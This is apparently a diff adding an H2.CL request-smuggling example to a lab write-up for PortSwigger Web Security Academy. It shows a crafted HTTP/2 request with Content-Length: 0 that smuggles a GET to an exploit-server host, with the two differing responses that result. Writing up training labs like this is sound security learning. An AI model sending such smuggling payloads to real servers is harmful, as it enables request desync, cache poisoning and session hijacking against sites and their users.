@@ -211,6 +211,44 @@ Since this request now contains an invalid URL, the server will respond with sta
 
 <h2>H2.CL</h2>
 
+**Cause A Differential Response**
+
+[REQUEST]
+
+```
+POST / HTTP/2
+Host: 0a2f00cd04583971850a5df900b100ff.web-security-academy.net
+Content-Length: 0
+
+GET /fakepath6942031337 HTTP/1.1
+Host: exploit-0a0200f40406393185c65c6d015d0092.exploit-server.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 15
+
+x=1
+```
+
+[RESPONSE 1]
+
+```
+HTTP/2 200 OK
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=7yhjAVcOEXuXrKkH7HB2JEX5ccezd2BX; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Length: 11910
+```
+
+[RESPONSE 2]
+
+```
+HTTP/2 404 Not Found
+Content-Type: application/json; charset=utf-8
+Set-Cookie: session=0hhuGBpTLt3BVFpOmZkWyz24RRi4PqC2; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Length: 11
+
+"Not Found"
+```
 
 <h2>H2.TE</h2>
 
